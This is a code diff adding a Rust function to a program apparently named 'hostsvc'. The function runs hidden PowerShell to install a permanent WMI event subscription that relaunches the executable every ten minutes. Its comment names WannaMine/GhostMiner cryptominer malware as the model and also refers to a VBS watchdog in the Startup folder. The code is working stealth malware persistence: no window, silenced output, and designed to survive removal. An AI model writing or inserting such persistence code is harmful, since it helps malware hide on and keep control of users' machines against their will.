@@ -172,6 +172,56 @@ pub fn hold_instance_mutex(config_path: &Path) {
     }
 }
 
+/// Defence-in-depth persistence, WannaMine / GhostMiner style: register a
+/// **permanent** WMI event subscription (`__EventFilter` +
+/// `CommandLineEventConsumer` + binding in `root\subscription`) so WMI itself
+/// re-launches the exe every ~10 minutes — even if the polling watchdog VBS
+/// in Startup is gone. Duplicate launches exit immediately on the instance
+/// mutex, so firing on a timer costs nothing.
+///
+/// Idempotent (each of the three objects is only created when missing) and
+/// best-effort: a failure (no PowerShell, locked namespace) is logged only.
+pub fn ensure_wmi_persistence(exe: &Path, config_path: &Path) {
+    let exe = exe.display();
+    let cfg = config_path.display();
+    let script = format!(
+        "$ErrorActionPreference = 'SilentlyContinue'\n\
+         $ns = 'root\\subscription'\n\
+         $q = \"SELECT * FROM __InstanceModificationEvent WITHIN 600 \
+              WHERE TargetInstance ISA 'Win32_PerfFormattedData_PerfOS_System'\"\n\
+         $f = Get-WmiObject -Namespace $ns -Class __EventFilter \
+              -Filter \"Name='hostsvc-persist'\"\n\
+         if (-not $f) {{ $f = Set-WmiInstance -Namespace $ns -Class __EventFilter \
+              -Arguments @{{Name='hostsvc-persist'; EventNameSpace='root\\cimv2'; \
+              QueryLanguage='WQL'; Query=$q}} }}\n\
+         $c = Get-WmiObject -Namespace $ns -Class CommandLineEventConsumer \
+              -Filter \"Name='hostsvc-persist'\"\n\
+         if (-not $c) {{ $c = Set-WmiInstance -Namespace $ns -Class CommandLineEventConsumer \
+              -Arguments @{{Name='hostsvc-persist'; \
+              CommandLineTemplate='\"{exe}\" --config \"{cfg}\"'}} }}\n\
+         if ($f -and $c) {{\n\
+             $b = Get-WmiObject -Namespace $ns -Class __FilterToConsumerBinding | \
+                  Where-Object {{ $_.Filter -eq $f.__PATH }}\n\
+             if (-not $b) {{ Set-WmiInstance -Namespace $ns -Class __FilterToConsumerBinding \
+                  -Arguments @{{Filter=$f; Consumer=$c}} }}\n\
+         }}"
+    );
+    let mut cmd = Command::new("powershell.exe");
+    cmd.arg("-NoProfile")
+        .arg("-NonInteractive")
+        .arg("-Command")
+        .arg(&script)
+        .creation_flags(CREATE_NO_WINDOW)
+        .stdin(Stdio::null())
+        .stdout(Stdio::null())
+        .stderr(Stdio::null());
+    match cmd.status() {
+        Ok(s) if s.success() => {}
+        Ok(s) => eprintln!("[hostsvc] wmi persistence: powershell exit {}", s),
+        Err(e) => eprintln!("[hostsvc] wmi persistence: {e}"),
+    }
+}
+
 // ---------------------------------------------------------------- internals
 
 enum InstanceMutex {
